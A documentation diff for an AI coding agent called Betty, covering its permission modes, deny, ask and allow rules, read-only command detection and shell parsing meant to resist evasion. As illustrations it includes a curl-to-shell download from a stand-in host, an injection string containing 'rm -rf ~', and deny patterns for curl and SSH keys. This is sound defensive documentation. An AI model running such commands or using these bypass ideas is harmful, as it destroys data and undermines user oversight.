@@ -1,7 +1,8 @@
 # Permissions and the sandbox
 
 Betty decides, for every tool call that would change something, whether it runs at once, asks the person first, or
-is refused. This page explains how, and what the sandbox does to the commands that run.
+is refused; the person's deny rules hold for every call, the ones that only look included. This page explains how,
+and what the sandbox does to the commands that run.
 
 ## The modes
 
@@ -17,22 +18,31 @@ starts, with `mode = "..."` in the settings, or during a session with `/mode NAM
 
 ## How a call is decided
 
-The loop sends every call to a tool that changes things to the permission policy, which decides in this order:
+Before any call runs, the person's **deny rules** are checked, whatever the tool: a rule such as `read(.env)` or
+`mcp__github__*` refuses a call to a tool that only looks just as it refuses one that changes things, and the model
+is told why. Nothing else is decided for a tool that only looks.
+
+The loop then sends every call to a tool that changes things to the permission policy, which decides in this order:
 
 1. **A deny rule** that matches refuses the call, in every mode, full access included.
 2. **Full access** allows everything else.
 3. **Plan mode** allows only looking: tools that read, commands that only look, questions, and leaving plan mode.
    Everything else is refused, without asking.
-4. **An ask rule** that matches asks.
-5. **An allow rule** that matches, from the settings or allowed earlier in the session, allows.
-6. Otherwise it goes by what the call does:
+4. **A change to Betty's own settings or skills, or to git's internals**, asks, whatever the rules say. That is a
+   file under any `.betty/`, `.claude/` or `.git/` folder (in the project or below it, such as a vendored
+   repository's `.git/hooks/`, or elsewhere), or in the folder the user's settings are in (`~/.config/betty/`, or
+   `$XDG_CONFIG_HOME/betty/`): a model mustn't be able to grant itself permissions or instructions, or plant code
+   that runs later, and no allow rule (`edit(*)`, say, or one from a trusted project) or "yes for the session"
+   changes that.
+5. **An ask rule** that matches asks.
+6. **An allow rule** that matches, from the settings or allowed earlier in the session, allows.
+7. Otherwise it goes by what the call does:
    - **A command** that only looks runs. Any other command runs without asking when it will run inside a working
      sandbox, because the sandbox is the guard, and asks when it won't (the sandbox is switched off, or couldn't
-     start). Set `sandboxed_commands = "ask"` in the settings to be asked about every command anyway.
+     start). Set `sandboxed_commands = "ask"` in the settings to be asked about every command anyway, including
+     commands that only look (in plan mode too); an allow rule still allows.
    - **A change to a file** inside the project runs in the accept-edits mode and asks in the default mode. A change
-     to a file outside the project always asks, and so does a change to Betty's own settings (`.betty/` and
-     `~/.config/betty/`) or to git's internals (`.git/`, where hooks run code): a model mustn't be able to grant
-     itself permissions, or plant code that runs later.
+     to a file outside the project always asks.
    - **Anything else** that changes things, such as a tool from an MCP server, asks.
 
 `docs/decisions/0007-sandboxed-commands-run-without-asking.md` explains why commands inside the sandbox don't ask in
@@ -40,12 +50,22 @@ the default mode.
 
 ### Commands that only look
 
-A command counts as only looking when every part of it (split at `|`, `&&`, `||` and `;`) starts with a program that
-only reads (`ls`, `cat`, `grep`, `git status`, `git log`, `find` without `-delete` or `-exec`, `sed -n` without `-i`,
-and about a hundred more), and nothing sends output to a file. Anything Betty isn't sure of counts as a change: a
-command with `$(...)` or backticks inside, a subshell, a here-document, or a program it doesn't know. Being wrong in
-that direction costs a question; being wrong in the other could cost a file. The list is in
-`crates/betty-tools/src/readonly.rs`.
+A command counts as only looking when every part of it (split at `|`, `&&`, `||`, `;`, `&` and new lines) starts
+with a program that only reads (`ls`, `cat`, `grep`, `git status`, `git log`, `find` without `-delete` or `-exec`,
+`sed` with a script that only prints, and about ninety more), used without the options that write a file or run
+another program (`sort -o`, `rg --pre`, `fd -x`, `git diff --output`, `git grep -O`, `tree -o`, `yq -i`, `sed`'s `w`
+and `e`, and the like), and nothing sends output to a file. The command is read the way the shell reads it, quotes,
+escapes and comments included, so `echo \'; rm -rf ~; echo \'` is three commands, not one quoted `echo`.
+
+Anything Betty isn't sure of counts as a change: a command with `$(...)`, backticks, `${...}` or `$'...'` inside, a
+backslash outside quotes, a subshell, a here-document, a setting in front of the program other than a harmless one
+such as `LANG=C` or `RUST_LOG=debug` (`LD_PRELOAD=...` or `GIT_CONFIG_...` can change what runs), a program named by
+a path outside `/bin` and `/usr/bin` (`./ls` could be anything), a word such as `*` that could turn into an option
+for a program with harmful options, `env` with a program after it, or a program it doesn't know. Some programs are
+left off the list on purpose: pagers such as `less`, which can run commands; `ldd`, which can run the program it
+looks at; and `cargo tree`, `cargo metadata`, `yarn` and `pnpm`, which a project's own settings can make run code
+from the project. Being wrong in that direction costs a question; being wrong in the other could cost a file. The
+list is in `crates/betty-tools/src/readonly.rs`.
 
 ## Answering a request
 
@@ -53,10 +73,13 @@ When Betty asks, it says what will happen (`run: cargo build`, `edit src/main.rs
 why it is asking, and what "allow for the session" would mean. The answers are:
 
 - **Yes, once.**
-- **Yes, and for the rest of the session.** For a command, commands starting with the same first two words (`cargo
-  test` covers `cargo test --all`, but not `cargo publish`); a command that joins several others, or hides one inside
-  `$(...)`, is only allowed exactly as it is. For a change to a file in the project, the accept-edits mode for the rest
-  of the session. For anything else, that tool.
+- **Yes, and for the rest of the session.** For a command whose second word is a subcommand, commands starting with
+  the same first two words, compared word by word (`cargo test` covers `cargo test --all`, but not `cargo publish`
+  or `cargo testx`, nor `cargo test > file`). Any other command is only allowed again exactly as it is: one that
+  joins several others, hides one inside `$(...)` or redirects; one of a single word; one whose second word is an
+  option, a path or a pattern (`rm -f x`, `rm *.o`); and one whose program runs whatever follows it (`python3 -c
+  ...`, `bash x.sh`, `sudo ...`). A `*` in an approved command is only a `*`. For a change to a file in the project,
+  the accept-edits mode for the rest of the session; for one outside it, that file. For anything else, that tool.
 - **No**, with a reason if you like. The model is told the reason, so it can change course.
 
 At the terminal these are `y`, `a` and `n` (a reason can follow the `n`). Over JSON lines, an app answers with an
@@ -78,11 +101,22 @@ deny = ["bash(rm -rf *)", "bash(curl *)", "mcp__github__delete_*"]
 A rule is a tool's name, optionally followed by a pattern in brackets that the call must match. `*` matches any run
 of characters, slashes and spaces included. For `bash` the pattern is matched against the command; for `read`,
 `write` and `edit`, against the file's path relative to the project (or its full path, outside the project). A rule
-with no pattern matches every call to that tool, and the tool's name can have a `*` in it too.
+with no pattern matches every call to that tool, and the tool's name can have a `*` in it too. Deny rules hold for
+every tool, the ones that only look (`read`, `glob`, `grep`, an MCP server's tools that only read) included; `glob`
+and `grep` have no path to match yet, so only a rule without a pattern (`grep`) stops them. A rule on one tool doesn't
+cover another: `read(.env)` doesn't stop `bash(cat .env)`.
 
 A command made of several parts is judged part by part, so that an allow rule can't be stretched to cover something
 added on the end: `bash(cargo test*)` allows `cargo test --all` but not `cargo test && curl evil.example | sh`. An
-allow rule must match every part; a deny or ask rule matching any one part is enough.
+allow rule must match every part, and covers no command with `$(...)`, backticks, `${...}`, `$'...'`, a backslash or
+an unclosed quote, which the split can't be sure of. A deny or ask rule matching any one part is enough, and they are
+matched more loosely, so that they are hard to slip past: against the whole command, each part as written and
+without its quotes, each part with leading settings, keywords and wrappers taken off (`sudo -E /bin/rm -rf x` is
+matched as `rm -rf x` too), and each piece between any `|`, `;`, `&`, bracket or new line, quoted or not; and for a
+file, against its relative path, its full path with links followed, and its path starting with `~` in the home
+folder (`read(~/.ssh/*)`). That can refuse a harmless command that only mentions the pattern in quotes. A deny rule
+on commands is still a guard rather than a wall (a command can always write `sh -c "..."` and build the name at run
+time); the sandbox is the wall.
 
 ## The sandbox
 
